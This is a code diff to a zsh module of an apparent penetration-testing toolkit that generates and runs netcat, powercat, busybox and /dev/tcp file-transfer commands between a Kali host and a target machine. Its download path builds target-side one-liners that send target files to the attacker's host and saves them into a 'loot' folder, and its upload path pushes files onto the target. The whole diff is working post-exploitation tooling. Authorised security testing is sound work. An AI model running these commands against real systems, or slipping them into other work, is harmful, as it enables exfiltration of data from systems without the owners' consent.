@@ -57,21 +57,95 @@ ii_fnc_pick_port() {
   return 1
 }
 
+# Build one target command. $1 shell, $2 method, $3 dir (up=target receives /
+# down=target sends), $4 mode (kl=kali listens / tl=target listens), $5 nc_path,
+# $6 lhost, $7 port, $8 file (target path). REPLY = the target-side command.
 ii_fnc_target_cmd() {
-  # $1 shell_type, $2 nc_path, $3 lhost, $4 port, $5 fpath, $6 mode (out=target receives, in=target sends).
-  # powershell wraps in cmd /c because PS 5.1 ">" is UTF-16 Out-File and "<" is unsupported.
-  # Download adds -q 0: traditional nc does not half-close on stdin EOF, so the
-  # sender must quit itself or both sides hang (verified on Kali nc v1.10).
-  local shell_type="$1" nc_path="$2" lhost_val="$3" port="$4" fpath="$5" mode="$6" inner
-  if [[ "$mode" == out ]]; then
-    inner="${nc_path} ${lhost_val} ${port} > ${fpath}"
-  else
-    inner="${nc_path} -q 0 ${lhost_val} ${port} < ${fpath}"
+  local shell="$1" method="$2" dir="$3" mode="$4" nc="$5" lhost="$6" port="$7" file="$8"
+  if [[ "$mode" == tl ]]; then
+    # Target listens; Kali dials it. Only listen-capable methods apply.
+    local bin="$nc"
+    [[ "$method" == busybox ]] && bin="busybox nc"
+    if [[ "$dir" == up ]]; then REPLY="${bin} -l -p ${port} > ${file}"
+    else REPLY="${bin} -l -p ${port} < ${file}"; fi
+    return 0
   fi
-  case "$shell_type" in
-    powershell) REPLY="cmd /c \"${inner}\"" ;;
-    *) REPLY="$inner" ;;
+  # KLTC: target connects to lhost. Download adds -q 0 so the sender quits on
+  # stdin EOF (traditional nc does not half-close); verified on Kali nc v1.10.
+  local inner
+  if [[ "$dir" == up ]]; then inner="${nc} ${lhost} ${port} > ${file}"
+  else inner="${nc} -q 0 ${lhost} ${port} < ${file}"; fi
+  case "${shell}/${method}" in
+    cmd/nc|bash/nc) REPLY="$inner" ;;
+    cmd/power) REPLY="powershell.exe -NoProfile -Command \"${inner}\"" ;;
+    powershell/nc) REPLY="cmd /c \"${inner}\"" ;;
+    powershell/powercat)
+      if [[ "$dir" == up ]]; then REPLY="powercat.exe -c ${lhost} -p ${port} -o ${file}"
+      else REPLY="powercat.exe -c ${lhost} -p ${port} -i ${file}"; fi ;;
+    bash/devtcp)
+      if [[ "$dir" == up ]]; then REPLY="cat > ${file} < /dev/tcp/${lhost}/${port}"
+      else REPLY="cat ${file} > /dev/tcp/${lhost}/${port}"; fi ;;
+    bash/busybox)
+      if [[ "$dir" == up ]]; then REPLY="busybox nc ${lhost} ${port} > ${file}"
+      else REPLY="busybox nc -q 0 ${lhost} ${port} < ${file}"; fi ;;
+    *) return 1 ;;
   esac
+  return 0
+}
+
+# Build the per-shell transfer-method catalog for a direction and mode. Sets
+# II_FNC_CATALOG to LABEL<TAB>COMMAND entries in display order.
+ii_fnc_build_catalog() {
+  local shell="$1" dir="$2" mode="$3" nc="$4" lhost="$5" port="$6" file="$7"
+  typeset -g II_FNC_CATALOG=()
+  local -a methods=()
+  local method cmd
+  if [[ "$mode" == tl ]]; then
+    methods=(nc busybox)
+  else
+    case "$shell" in
+      cmd) methods=(nc power) ;;
+      powershell) methods=(nc powercat) ;;
+      bash) methods=(nc devtcp busybox) ;;
+    esac
+  fi
+  for method in "${methods[@]}"; do
+    ii_fnc_target_cmd "$shell" "$method" "$dir" "$mode" "$nc" "$lhost" "$port" "$file" || continue
+    cmd="$REPLY"
+    II_FNC_CATALOG+=("${method}"$'\t'"${cmd}")
+  done
+}
+
+# Run the Kali-side backend. $1 dir, $2 mode, $3 port, $4 lhost, $5 rhost,
+# $6 lfile, $7 outfile, $8 bytes, $9 base (target filename). KLTC listens; TLKC
+# dials rhost and retries until the target listener accepts (a refused connect
+# fails before any data flows, so the wait is safe).
+ii_fnc_run_backend() {
+  local dir="$1" mode="$2" port="$3" lhost="$4" rhost="$5" lfile="$6" outfile="$7" bytes="$8" base="$9"
+  (( $+commands[nc] )) || { print -u2 -- 'ii: fast-nc-cmdgen: required command not found: nc'; return 1; }
+  if [[ "$mode" == kl ]]; then
+    if [[ "$dir" == up ]]; then
+      # -q 0: quit after the file is fully sent (stdin EOF); the target receiver
+      # exits on the resulting EOF. Ctrl-C aborts at any time.
+      print -r -- "sending ${lfile##*/} (${bytes} bytes) on 0.0.0.0:${port}; listener auto-exits after transfer; verify the target file is ${bytes} bytes"
+      nc -l -p "$port" -q 0 <"$lfile"
+    else
+      # The target command carries -q 0 so the sender quits after sending; this
+      # listener then exits on the resulting EOF. Ctrl-C aborts at any time.
+      print -r -- "receiving ${base} into ${outfile} on 0.0.0.0:${port}; both sides auto-exit when the transfer finishes"
+      nc -l -p "$port" -q 0 >"$outfile"
+    fi
+    return $?
+  fi
+  if [[ "$dir" == up ]]; then
+    print -r -- "connecting to ${rhost}:${port} (waiting for target listener; Ctrl-C to abort)..."
+    until nc -q 0 "$rhost" "$port" <"$lfile" 2>/dev/null; do sleep 1; done
+    print -r -- "sent ${bytes} bytes to ${rhost}:${port}"
+  else
+    print -r -- "connecting to ${rhost}:${port} (waiting for target listener; Ctrl-C to abort)..."
+    until nc -q 0 "$rhost" "$port" >"$outfile" 2>/dev/null; do sleep 1; done
+    print -r -- "received ${base} into ${outfile}"
+  fi
 }
 
 ii_fnc_loot_name() {
@@ -95,7 +169,7 @@ ii_fnc_loot_name() {
 ii_fnc_upload() {
   # Storage locals use _val suffixes so they do not shadow the globals that
   # ii_fnc_resolve_var looks up dynamically.
-  local shell_type='' nc_path_val='' lfile_val='' rdir_val='' lport_val=''
+  local shell_type='' nc_path_val='' lfile_val='' rdir_val='' lport_val='' pic=0 pic_keyword='' connect=0
   while (( $# )); do
     case "$1" in
       --shell) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --shell needs a value'; return 2; }; shell_type="$2"; shift ;;
@@ -103,28 +177,44 @@ ii_fnc_upload() {
       --lfile) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --lfile needs a value'; return 2; }; lfile_val="$2"; shift ;;
       --rdir) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --rdir needs a value'; return 2; }; rdir_val="$2"; shift ;;
       --lport) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --lport needs a value'; return 2; }; lport_val="$2"; shift ;;
+      --pic) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
+      --connect) connect=1 ;;
       *) print -u2 -- "ii: fast-nc-cmdgen: unknown upload option: $1"; return 2 ;;
     esac
     shift
   done
+  local mode=kl
+  (( connect )) && mode=tl
   case "$shell_type" in
     cmd|powershell|bash) ;;
     '')
-      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen upload --shell (cmd|powershell|bash) --nc-path PATH [--lfile P] [--rdir D] [--lport N]'
+      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen upload --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]'
       return 2 ;;
     *) print -u2 -- "ii: fast-nc-cmdgen: unsupported shell type: $shell_type"; return 2 ;;
   esac
 
-  local lhost_val=''
-  ii_fnc_resolve_var lhost
-  lhost_val="$REPLY"
-  [[ -n "$lhost_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: lhost is not set; use ii s lhost <ip>'; return 1; }
+  # KLTC: target connects to Kali, so lhost is required. TLKC: Kali dials the
+  # target, so rhost (target IP) is required instead.
+  local lhost_val='' rhost_val=''
+  if [[ "$mode" == kl ]]; then
+    ii_fnc_resolve_var lhost
+    lhost_val="$REPLY"
+    [[ -n "$lhost_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: lhost is not set; use ii s lhost <ip>'; return 1; }
+  else
+    ii_fnc_resolve_var rhost
+    rhost_val="$REPLY"
+    [[ -n "$rhost_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: rhost is not set (target IP for --connect); use ii s rhost <ip>'; return 1; }
+  fi
 
+  # nc_path is optional; default by shell. Only the nc/power methods reference it.
   if [[ -z "$nc_path_val" ]]; then
     ii_fnc_resolve_var nc_path
     nc_path_val="$REPLY"
   fi
-  [[ -n "$nc_path_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: nc_path is required (target nc location); use --nc-path PATH'; return 1; }
+  case "$shell_type" in
+    cmd|powershell) [[ -n "$nc_path_val" ]] || nc_path_val='nc.exe' ;;
+    bash) [[ -n "$nc_path_val" ]] || nc_path_val='nc' ;;
+  esac
 
   if [[ -z "$lfile_val" ]]; then
     ii_fnc_resolve_var lfile
@@ -171,42 +261,45 @@ ii_fnc_upload() {
       ;;
   esac
 
-  if [[ -z "$lport_val" ]]; then
-    ii_fnc_resolve_var lport
-    lport_val="$REPLY"
-  fi
+  # KLTC probes the local port (Kali listens). TLKC: the listener is on the
+  # target, so a local bind test is meaningless; use an explicit lport or 443.
   local port
-  ii_fnc_pick_port "$lport_val" || return 1
-  port="$REPLY"
-
-  local bytes header
-  bytes="$(wc -c <"$lfile_val" | tr -d '[:space:]')"
-  case "$shell_type" in
-    cmd) header='[ Windows ]' ;;
-    powershell) header='[ PowerShell ]' ;;
-    bash) header='[ Bash ]' ;;
-  esac
-
-  ii_fnc_target_cmd "$shell_type" "$nc_path_val" "$lhost_val" "$port" "$rfile" out
-  local tcmd="$REPLY"
-
-  if ii_zsh_color_enabled; then
-    print -r -- $'\e[35m'"$header"$'\e[0m'
+  if [[ "$mode" == tl ]]; then
+    if [[ -n "$lport_val" ]]; then port="$lport_val"; else port=443; fi
   else
-    print -r -- "$header"
+    ii_fnc_pick_port "$lport_val" || return 1
+    port="$REPLY"
   fi
-  print -r -- "$tcmd"
 
-  (( $+commands[nc] )) || { print -u2 -- 'ii: fast-nc-cmdgen: required command not found: nc'; return 1; }
-  print -r -- ''
-  # -q 0: quit after the file is fully sent (stdin EOF); the target receiver
-  # exits on the resulting EOF. Ctrl-C aborts at any time.
-  print -r -- "sending ${file_name} (${bytes} bytes) on 0.0.0.0:${port}; listener auto-exits after transfer; verify the target file is ${bytes} bytes"
-  nc -l -p "$port" -q 0 <"$lfile_val"
+  local bytes header entry picked
+  bytes="$(wc -c <"$lfile_val" | tr -d '[:space:]')"
+
+  ii_fnc_build_catalog "$shell_type" up "$mode" "$nc_path_val" "$lhost_val" "$port" "$rfile"
+
+  if (( pic )); then
+    ii_pick_method fast-nc-cmdgen "$pic_keyword" "${II_FNC_CATALOG[@]}" || return $?
+    picked="$REPLY"
+    if ii_zsh_clip_copy "$picked"; then print -r -- "copied ${II_PICK_METHOD_LABEL} to clipboard"
+    else print -u2 -- 'ii: fast-nc-cmdgen: clipboard copy failed; command follows'; print -r -- "$picked"; fi
+  else
+    case "$shell_type" in
+      cmd) header='[ Windows ]' ;;
+      powershell) header='[ PowerShell ]' ;;
+      bash) header='[ Bash ]' ;;
+    esac
+    if ii_zsh_color_enabled; then
+      print -r -- $'\e[35m'"$header"$'\e[0m'
+    else
+      print -r -- "$header"
+    fi
+    for entry in "${II_FNC_CATALOG[@]}"; do print -r -- "${entry#*$'\t'}"; done
+  fi
+
+  ii_fnc_run_backend up "$mode" "$port" "$lhost_val" "$rhost_val" "$lfile_val" '' "$bytes" "$file_name"
 }
 
 ii_fnc_download() {
-  local shell_type='' nc_path_val='' rfile_val='' ldir_val='' lport_val=''
+  local shell_type='' nc_path_val='' rfile_val='' ldir_val='' lport_val='' pic=0 pic_keyword='' connect=0
   while (( $# )); do
     case "$1" in
       --shell) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --shell needs a value'; return 2; }; shell_type="$2"; shift ;;
@@ -214,28 +307,41 @@ ii_fnc_download() {
       --rfile) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --rfile needs a value'; return 2; }; rfile_val="$2"; shift ;;
       --ldir) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --ldir needs a value'; return 2; }; ldir_val="$2"; shift ;;
       --lport) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --lport needs a value'; return 2; }; lport_val="$2"; shift ;;
+      --pic) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
+      --connect) connect=1 ;;
       *) print -u2 -- "ii: fast-nc-cmdgen: unknown download option: $1"; return 2 ;;
     esac
     shift
   done
+  local mode=kl
+  (( connect )) && mode=tl
   case "$shell_type" in
     cmd|powershell|bash) ;;
     '')
-      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) --nc-path PATH [--rfile P] [--ldir D] [--lport N]'
+      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]'
       return 2 ;;
     *) print -u2 -- "ii: fast-nc-cmdgen: unsupported shell type: $shell_type"; return 2 ;;
   esac
 
-  local lhost_val=''
-  ii_fnc_resolve_var lhost
-  lhost_val="$REPLY"
-  [[ -n "$lhost_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: lhost is not set; use ii s lhost <ip>'; return 1; }
+  local lhost_val='' rhost_val=''
+  if [[ "$mode" == kl ]]; then
+    ii_fnc_resolve_var lhost
+    lhost_val="$REPLY"
+    [[ -n "$lhost_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: lhost is not set; use ii s lhost <ip>'; return 1; }
+  else
+    ii_fnc_resolve_var rhost
+    rhost_val="$REPLY"
+    [[ -n "$rhost_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: rhost is not set (target IP for --connect); use ii s rhost <ip>'; return 1; }
+  fi
 
   if [[ -z "$nc_path_val" ]]; then
     ii_fnc_resolve_var nc_path
     nc_path_val="$REPLY"
   fi
-  [[ -n "$nc_path_val" ]] || { print -u2 -- 'ii: fast-nc-cmdgen: nc_path is required (target nc location); use --nc-path PATH'; return 1; }
+  case "$shell_type" in
+    cmd|powershell) [[ -n "$nc_path_val" ]] || nc_path_val='nc.exe' ;;
+    bash) [[ -n "$nc_path_val" ]] || nc_path_val='nc' ;;
+  esac
 
   if [[ -z "$rfile_val" ]]; then
     ii_fnc_resolve_var rfile
@@ -275,48 +381,48 @@ ii_fnc_download() {
     ldir_val="$(pwd)/ii-loot"
   fi
 
-  if [[ -z "$lport_val" ]]; then
-    ii_fnc_resolve_var lport
-    lport_val="$REPLY"
-  fi
   local port
-  ii_fnc_pick_port "$lport_val" || return 1
-  port="$REPLY"
+  if [[ "$mode" == tl ]]; then
+    if [[ -n "$lport_val" ]]; then port="$lport_val"; else port=443; fi
+  else
+    ii_fnc_pick_port "$lport_val" || return 1
+    port="$REPLY"
+  fi
 
   mkdir -p -- "$ldir_val" || { print -u2 -- "ii: fast-nc-cmdgen: cannot create ldir: $ldir_val"; return 1; }
   ii_fnc_loot_name "$ldir_val" "$base"
   local outfile="$REPLY"
 
-  local header
-  case "$shell_type" in
-    cmd) header='[ Windows ]' ;;
-    powershell) header='[ PowerShell ]' ;;
-    bash) header='[ Bash ]' ;;
-  esac
+  local header entry picked
+  ii_fnc_build_catalog "$shell_type" down "$mode" "$nc_path_val" "$lhost_val" "$port" "$rfile_val"
 
-  ii_fnc_target_cmd "$shell_type" "$nc_path_val" "$lhost_val" "$port" "$rfile_val" in
-  local tcmd="$REPLY"
-
-  if ii_zsh_color_enabled; then
-    print -r -- $'\e[35m'"$header"$'\e[0m'
+  if (( pic )); then
+    ii_pick_method fast-nc-cmdgen "$pic_keyword" "${II_FNC_CATALOG[@]}" || return $?
+    picked="$REPLY"
+    if ii_zsh_clip_copy "$picked"; then print -r -- "copied ${II_PICK_METHOD_LABEL} to clipboard"
+    else print -u2 -- 'ii: fast-nc-cmdgen: clipboard copy failed; command follows'; print -r -- "$picked"; fi
   else
-    print -r -- "$header"
+    case "$shell_type" in
+      cmd) header='[ Windows ]' ;;
+      powershell) header='[ PowerShell ]' ;;
+      bash) header='[ Bash ]' ;;
+    esac
+    if ii_zsh_color_enabled; then
+      print -r -- $'\e[35m'"$header"$'\e[0m'
+    else
+      print -r -- "$header"
+    fi
+    for entry in "${II_FNC_CATALOG[@]}"; do print -r -- "${entry#*$'\t'}"; done
   fi
-  print -r -- "$tcmd"
 
-  (( $+commands[nc] )) || { print -u2 -- 'ii: fast-nc-cmdgen: required command not found: nc'; return 1; }
-  print -r -- ''
-  # The target command carries -q 0 so the sender quits after sending; this
-  # listener then exits on the resulting EOF. Ctrl-C aborts at any time.
-  print -r -- "receiving ${base} into ${outfile} on 0.0.0.0:${port}; both sides auto-exit when the transfer finishes"
-  nc -l -p "$port" -q 0 >"$outfile"
+  ii_fnc_run_backend down "$mode" "$port" "$lhost_val" "$rhost_val" '' "$outfile" '' "$base"
 }
 
 ii_module_fast_nc_cmdgen_run() {
   local subcommand="${1:-}"
   if [[ -z "$subcommand" ]]; then
-    print -r -- 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) --nc-path PATH [--lfile P] [--rdir D] [--lport N]'
-    print -r -- '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) --nc-path PATH [--rfile P] [--ldir D] [--lport N]'
+    print -r -- 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]'
+    print -r -- '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]'
     return 0
   fi
   shift
